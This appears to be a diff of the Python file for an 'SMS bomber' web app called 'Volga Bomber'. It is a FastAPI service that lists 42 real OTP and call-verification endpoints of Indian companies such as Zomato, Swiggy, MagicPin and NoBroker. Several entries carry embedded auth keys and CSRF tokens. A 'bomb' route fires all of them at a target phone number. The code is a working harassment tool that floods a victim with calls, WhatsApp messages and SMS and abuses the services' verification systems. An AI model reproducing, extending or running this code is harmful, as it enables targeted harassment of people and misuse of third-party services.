@@ -1,10 +1,9 @@
 # language: Python, file: main.py, runtime: Python 3.11
+# Volga Bomber — 42 endpoints (4 call + 6 WA + 32 SMS), Vercel ready
 import asyncio
 import httpx
 from fastapi import FastAPI, Request
 from fastapi.responses import FileResponse, JSONResponse
-from fastapi.staticfiles import StaticFiles
-import os
 
 app = FastAPI()
 
@@ -14,19 +13,19 @@ HEADERS = {
 }
 
 APIS = [
-    # CALL (4)
+    # ===== CALL (4) =====
     {"name":"Zomato_Call","method":"POST","url":"https://www.zomato.com/php/asyncLogin.php","headers":{"Content-Type":"application/x-www-form-urlencoded"},"data":"phone={phone}"},
     {"name":"Swiggy_Call","method":"POST","url":"https://profile.swiggy.com/api/v3/app/request_call_verification","headers":{"Content-Type":"application/json"},"json":{"mobile":"{phone}"}},
     {"name":"MagicPin_Call","method":"POST","url":"https://webapi.magicpin.in/ultron-web/sentAuthOtp_v2/","headers":{"Content-Type":"application/json","auth-secret-key":"kQLMCQBrfevxhzuPpFWT","origin":"https://magicpin.in","referer":"https://magicpin.in/"},"json":{"phoneNumber":"91{phone}","authMethod":"call","token":""}},
     {"name":"Refyne_Call","method":"POST","url":"https://prod-api.refyne.co.in/auth/v3/send-otp","headers":{"Content-Type":"application/json"},"json":{"channel":"IVR","recipient":"{phone}"}},
-    # WHATSAPP (6)
+    # ===== WHATSAPP (6) =====
     {"name":"MuscleBlaze_WA","method":"GET","url":"https://www.muscleblaze.com/veronica/user/validate/whatsapp/9/{phone}/signup?plt=2&st=9","headers":{"HKAUTH":"396144437|9l7fQT5m5HJtTrXqRZiWdQ==","pageuri":"/","st":"9","plt":"2"}},
     {"name":"KPN_WhatsApp","method":"POST","url":"https://api.kpnfresh.com/s/authn/api/v1/otp-generate?channel=WEB","headers":{"Content-Type":"application/json"},"json":{"phone_number":{"number":"{phone}","country_code":"+91"}}},
     {"name":"HERE_WA","method":"POST","url":"https://app-api.here.co.in/users/v1/customer-portal/send-otp-for-portal","headers":{"Content-Type":"application/json"},"json":{"mobile":"{phone}","countryCodeId":"b43569eb-6798-43fb-8d27-47d55d7c544b","source":"whatsapp"}},
     {"name":"VisitApp_WA","method":"POST","url":"https://api.getvisitapp.com/v3/new-auth/login-phone","headers":{"Content-Type":"application/json"},"json":{"channel":"whatsapp","resend":True,"countryCode":91,"phone":"{phone}","platform":"WEB"}},
     {"name":"Havells_WA","method":"POST","url":"https://havells.com/otplogin/account/otploginpost/","headers":{"Content-Type":"application/x-www-form-urlencoded"},"data":"form_key=GvFYqgGVWCkuLoNT&mobile_number={phone}&is_whatsapp_promo=on"},
     {"name":"Refyne_WA","method":"POST","url":"https://prod-api.refyne.co.in/auth/v3/send-otp","headers":{"Content-Type":"application/json"},"json":{"channel":"WHATSAPP","recipient":"{phone}"}},
-    # SMS (32)
+    # ===== SMS (32) =====
     {"name":"NoBroker","method":"POST","url":"https://www.nobroker.in/api/v3/account/otp/send","headers":{"Content-Type":"application/x-www-form-urlencoded"},"data":"phone={phone}&countryCode=IN"},
     {"name":"Housing","method":"POST","url":"https://login.housing.com/api/v2/send-otp","headers":{"Content-Type":"application/json"},"json":{"phone":"{phone}","country_url_name":"in"}},
     {"name":"Swiggy_SMS","method":"POST","url":"https://www.swiggy.com/mapi/auth/sms-otp","headers":{"Content-Type":"application/json","origin":"https://www.swiggy.com","referer":"https://www.swiggy.com/auth"},"json":{"mobile":"{phone}","_csrf":"wYqwp6Boyjtu-la46bXHvrfnJrrsKmi4MmM3RTGk"}},
@@ -106,7 +105,6 @@ async def bomb(req: Request):
     return {"ok": sum(1 for r in results if r), "total": len(ordered)}
 
 
-# Serve index.html on root — Vercel static deployment
 @app.get("/")
 async def index():
     return FileResponse("index.html", media_type="text/html")
